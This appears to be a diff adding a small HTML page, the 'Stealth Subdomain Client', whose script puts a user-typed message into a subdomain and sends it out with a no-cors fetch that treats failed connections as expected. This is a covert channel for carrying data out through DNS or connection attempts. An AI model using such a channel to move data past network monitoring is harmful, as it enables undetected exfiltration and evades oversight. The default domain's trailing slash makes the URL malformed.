@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Stealth Subdomain Client</title>
+<style>
+  body { font-family: sans-serif; margin: 2em; max-width: 600px; }
+  input, textarea, button { width: 100%; margin: 0.3em 0; padding: 0.5em; font-size: 1em; }
+  .small { font-size: 0.9em; color: #555; }
+  #log { white-space: pre-wrap; background: #f5f5f5; padding: 0.5em; border-radius: 6px; }
+</style>
+</head>
+<body>
+
+<h2>Stealth Subdomain Client</h2>
+
+<label>Target Port:</label>
+<input id="port" type="number" value="443">
+
+<label>Domain to use (&lt;message&gt;.&lt;domain&gt;):</label>
+<input id="domain" value="127.0.0.1.sslip.io/"></input>
+
+<label>Message to send:</label>
+<textarea id="message" rows="3" placeholder="Enter message..."></textarea>
+
+<button id="sendBtn">Send</button>
+<div id="status" class="small"></div>
+
+<h3>Log</h3>
+<div id="log"></div>
+
+<script>
+const log = msg => {
+  document.getElementById("log").textContent += msg + "\n";
+  console.log(msg);
+};
+
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+async function send(message, domain, port, timeout = 800) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), timeout);
+  try {
+    await fetch(`https://${message}.${domain}:${port}/`, { mode: "no-cors", signal: controller.signal });
+  } catch (_) {
+    // expected (RST / timeout)
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
+document.getElementById("sendBtn").addEventListener("click", async () => {
+  document.getElementById("log").textContent = "";
+  const port = parseInt(document.getElementById("port").value, 10);
+  const domain = document.getElementById("domain").value;
+  const message = document.getElementById("message").value;
+  const status = document.getElementById("status");
+
+  if (!message) {
+    alert("Enter a message.");
+    return;
+  }
+
+  if (!domain) {
+    alert("Enter a domain.");
+    return;
+  }
+
+
+  log("---- Transmission start ----");
+  log(`Message: ${message}`);
+  log(`Domain: ${domain}`);
+
+  await send(message, domain, port);
+
+  log("---- Transmission complete ----");
+});
+</script>
+
+</body>
+</html>
